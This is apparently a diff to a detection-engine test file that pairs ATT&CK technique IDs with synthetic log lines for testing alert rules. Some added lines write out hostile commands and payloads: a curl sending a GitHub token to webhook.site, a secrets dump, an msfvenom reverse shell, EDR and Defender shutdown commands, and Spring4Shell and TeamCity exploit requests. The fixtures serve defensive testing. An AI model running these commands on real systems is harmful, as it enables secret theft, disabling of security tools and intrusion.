@@ -720,7 +720,7 @@ export const SCENARIOS: Scenario[] = [
   // ── Batch: rules that could not fire without a verdict word (2.1050.0) ─────
   // Every one of these rules had EVERY branch waiting for a product to state a
   // conclusion. These are the lines the protocol or the system actually emits.
-  { technique: "T0855", desc: "Modbus write single register to a PLC holding register", line: "<134>Aug 19 13:00:00 ot-fw01 ids: modbus function code 0x06 write single register unit=3 addr=40001 value=0 from 10.0.0.9 to plc01" },
+  { technique: "T0855", desc: "Modbus write single register to a PLC holding register from an unapproved source", line: "<134>Aug 19 13:00:00 ot-fw01 ids: modbus function code 0x06 write single register unit=3 addr=40001 value=0 from 10.0.0.9 to plc01 — source not in the approved master list" },
   { technique: "T0855", desc: "DNP3 direct operate to an outstation", line: "<134>Aug 19 13:01:00 ot-ids01 dnp3: direct operate 0x05 to outstation 12 point 4 from the engineering VLAN" },
   { technique: "T0855", desc: "CIP write tag service against a Logix controller", line: "<134>Aug 19 13:02:00 ot-ids01 enip: CIP write tag service 0x4D to Logix controller 10.10.0.7 tag=Pump_Speed_SP" },
   { technique: "T0855", desc: "BACnet WriteProperty to a building controller", line: "<134>Aug 19 13:03:00 bms-ids01 bacnet: WriteProperty to device 12001 object analog-output 3 present-value 0 from 10.0.0.9" },
@@ -914,7 +914,48 @@ export const SCENARIOS: Scenario[] = [
   { technique: "T1552.004", desc: "PKCS#11 wrap called on an extractable key", line: "<134>Aug 22 09:20:00 hsm01 luna: C_WrapKey called on a key marked CKA_EXTRACTABLE true" },
   { technique: "T1078.001", desc: "HSM security-officer login from an external address", line: "<134>Aug 22 09:21:00 hsm01 luna: security officer login from 203.0.113.5" },
   { technique: "T1071.001", desc: "IcedID loader executed on a workstation", line: "<134>Aug 22 09:25:00 ws-4471 edr: IcedID loader executed, injecting into explorer.exe" },
-  { technique: "T0855", desc: "Modbus write-single-register from an unexpected master", line: "<134>Aug 22 09:30:00 ics-ids01 modbus: Modbus function code 0x06 write single register from 10.9.9.9" },
+  { technique: "T0855", desc: "Modbus write-single-register from an unexpected master", line: "<134>Aug 22 09:30:00 ics-ids01 modbus: Modbus function code 0x06 write single register from 10.9.9.9, unexpected master for this segment" },
   { technique: "T0855", desc: "IEC-104 single command from an unauthorised address", line: "<134>Aug 22 09:31:00 ics-ids01 iec104: IEC-104 C_SC_NA_1 single command from an unauthorised address" },
   { technique: "T1486", desc: "Files renamed in bulk with a LockBit extension", line: "<134>Aug 22 09:35:00 fs01 fsrm: 4120 files renamed with the .lockbit extension on the finance share" },
+  // ── 2.1089.0 — six more criticals nothing had ever reached ───────────────
+  { technique: "T1552.007", desc: "etcd secrets read directly with etcdctl", line: "<134>Aug 22 11:01:00 node-4 etcd: etcdctl --insecure-skip-tls-verify get /registry/secrets/ --prefix" },
+  { technique: "T1552.007", desc: "etcd client certificate auth switched off", line: "<134>Aug 22 11:02:00 node-4 kubelet: etcd started with client-cert-auth=false" },
+  { technique: "T1071.001", desc: "BLINDINGCAN implant staged on a workstation", line: "<134>Aug 22 11:05:00 ws-4471 edr: BLINDINGCAN implant staged, Lazarus group attribution" },
+  { technique: "T1071.001", desc: "TraderTraitor campaign infrastructure contacted", line: "<134>Aug 22 11:06:00 ti01 intel: TraderTraitor campaign infrastructure observed from 10.2.3.4" },
+  { technique: "T1213", desc: "Bulk export from a legal document management system", line: "<134>Aug 22 11:10:00 dms01 imanage: iManage bulk export of 4120 documents by user jdoe" },
+  { technique: "T1014", desc: "eBPF program loaded with a kprobe program type", line: "<85>Aug 22 11:15:00 lnx01 auditd: bpf(BPF_PROG_LOAD) with BPF_PROG_TYPE_KPROBE from pid 4412 uid=0" },
+  { technique: "T1014", desc: "BPFDoor implant listening on a raw socket", line: "<85>Aug 22 11:16:00 lnx01 edr: BPFDoor implant detected listening on a raw socket" },
+  { technique: "T1556.003", desc: "PAM stack modified on the SSH service", line: "<85>Aug 22 11:20:00 lnx01 auditd: type=SYSCALL nametype=CREATE name=\"/etc/pam.d/sshd\" modified by uid=0 auid=1001" },
+  { technique: "T1556.003", desc: "pam_unix.so fails its package hash", line: "<85>Aug 22 11:21:00 lnx01 aide: pam_unix.so replaced, package hash mismatch reported by rpm -V" },
+  { technique: "T1486", desc: "LockBit spreading over SMB", line: "<134>Aug 22 11:25:00 srv-12 edr: LockBit lateral spread over SMB to 41 hosts" },
+  // ── 2.1092.0 note on the two Modbus lines above ──────────────────────────
+  // They used to carry no evidence at all that the source was unexpected — just
+  // an ordinary write — while the benign corpus held a near-identical write
+  // labelled CLEAN. The rule could only satisfy both by firing on every write in
+  // the plant, which it did, at critical. The judgement an ICS monitor actually
+  // publishes is now in the line, and the rule requires it.
+  // ── 2.1092.0 — prose-chain criticals rewritten on real vendor evidence ────
+  // Each of these rules previously required a log line to narrate the attack in
+  // the rule author's own words ("Zerologon.*detect", "known.*malware.*hash
+  // .*executed"). These are the lines the products actually write.
+  { technique: "T1210", desc: "Zerologon: machine account password reset from an anonymous session", line: "<134>Aug 22 12:01:00 dc01 Security: 4742 A computer account was changed. Subject: ANONYMOUS LOGON, Target Account: DC01$, PasswordLastSet changed" },
+  { technique: "T1210", desc: "Zerologon: NetrServerAuthenticate3 with an all-zero client challenge", line: "<134>Aug 22 12:02:00 zeek01 dce_rpc: netlogon NetrServerAuthenticate3 client_challenge=0000000000000000 from 10.9.9.9" },
+  { technique: "T1068", desc: "PrintNightmare: spooler fails to load an attacker plug-in", line: "<134>Aug 22 12:05:00 srv-print01 PrintService-Admin: 808 The print spooler failed to load a plug-in module UNIDRV.DLL, error code 0x45A" },
+  { technique: "T1068", desc: "PrintNightmare: RpcAddPrinterDriverEx pointing at a UNC path", line: "<134>Aug 22 12:06:00 srv-print01 rpc: RpcAddPrinterDriverEx driver path \\\\10.9.9.9\\share\\evil.dll from 10.9.9.9" },
+  { technique: "T1190", desc: "Spring4Shell payload in a web access log", line: "<134>Aug 22 12:10:00 web01 nginx: 10.9.9.9 - - \"POST /app HTTP/1.1\" 200 - \"class.module.classLoader.resources.context.parent.pipeline.first.pattern=%25%7Bc2%7Di\"" },
+  { technique: "T1190", desc: "Spring4Shell payload sent URL-encoded", line: "<134>Aug 22 12:11:00 web01 apache: 10.9.9.9 - - \"GET /?class%2emodule%2eclassLoader%2eDefaultAssertionStatus=nonsense HTTP/1.1\" 400" },
+  { technique: "T1562.001", desc: "CrowdStrike sensor service stopped from the command line", line: "<134>Aug 22 12:15:00 ws-4471 Sysmon: Process Create: sc.exe stop CSFalconService, ParentImage: C:\\Windows\\System32\\cmd.exe" },
+  { technique: "T1562.001", desc: "SentinelOne agent unloaded with its own control tool", line: "<134>Aug 22 12:16:00 ws-4471 Sysmon: Process Create: SentinelCtl.exe unload -a, User: CORP\\svc-deploy" },
+  { technique: "T1562.001", desc: "Defender real-time monitoring switched off", line: "<134>Aug 22 12:20:00 ws-4471 PowerShell: Set-MpPreference -DisableRealtimeMonitoring $true" },
+  { technique: "T1562.001", desc: "Defender reports real-time protection disabled", line: "<134>Aug 22 12:21:00 ws-4471 Windows Defender: 5001 Real-time protection was disabled by CORP\\jdoe" },
+  { technique: "T1562.001", desc: "Defender exclusion carved for a user-writable path", line: "<134>Aug 22 12:22:00 ws-4471 PowerShell: Add-MpPreference -ExclusionPath C:\\Users\\Public\\Downloads" },
+  { technique: "T1204.002", desc: "EDR convicts an executed file by hash", line: "<134>Aug 22 12:25:00 ws-4471 edr: process blocked sha256=9f2b4a1c8e7d3f60a5b1c9e8d7f6a5b4c3d2e1f009a8b7c6d5e4f3a2b1c0d9e8 verdict=malicious threat_name=Trojan.GenericKD" },
+  { technique: "T1059", desc: "Meterpreter session opened by a Metasploit handler", line: "<134>Aug 22 12:30:00 attacker-srv msf: [*] Meterpreter session 1 opened (10.9.9.9:4444 -> 10.1.2.3:49512)" },
+  { technique: "T1059", desc: "Metasploit reverse_tcp payload named in a process line", line: "<134>Aug 22 12:31:00 ws-4471 Sysmon: Process Create: msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.9.9.9 -f exe" },
+  { technique: "T1552.004", desc: "GitHub Actions workflow dumping every secret", line: "<134>Aug 22 12:35:00 gha-runner GitHub Actions: run: echo '${{ toJSON(secrets) }}' | base64 -w0" },
+  { technique: "T1552.004", desc: "Runner token posted to a collector host", line: "<134>Aug 22 12:36:00 gha-runner GitHub Actions: run: curl -d \"$GITHUB_TOKEN\" https://webhook.site/9f2b4a1c" },
+  { technique: "T1190", desc: "TeamCity CVE-2024-27198 auth bypass request", line: "<134>Aug 22 12:40:00 teamcity01 access: 10.9.9.9 - - \"POST /hax?jsp=/app/rest/users;.jsp HTTP/1.1\" 200 512" },
+  { technique: "T1098", desc: "GCP IAM binding granting owner to allUsers", line: "<134>Aug 22 12:45:00 gcp-audit cloudaudit: methodName=SetIamPolicy resource=projects/acme-prod binding members=allUsers role=roles/owner" },
+  { technique: "T0855", desc: "Modbus coil write flagged as outside the operator baseline", line: "<134>Aug 22 12:50:00 ics-ids01 nozomi: Modbus WRITE_SINGLE_COIL to PLC-3 from 10.9.9.9 — source not in baseline operator allow-list" },
+  { technique: "T1098.003", desc: "Global Administrator granted through the Graph API", line: "<134>Aug 22 12:55:00 entra-audit AuditLogs: Add member to role, targetResources role=Global Administrator, initiatedBy app=Microsoft Graph, actor=svc-automation" },
 ];
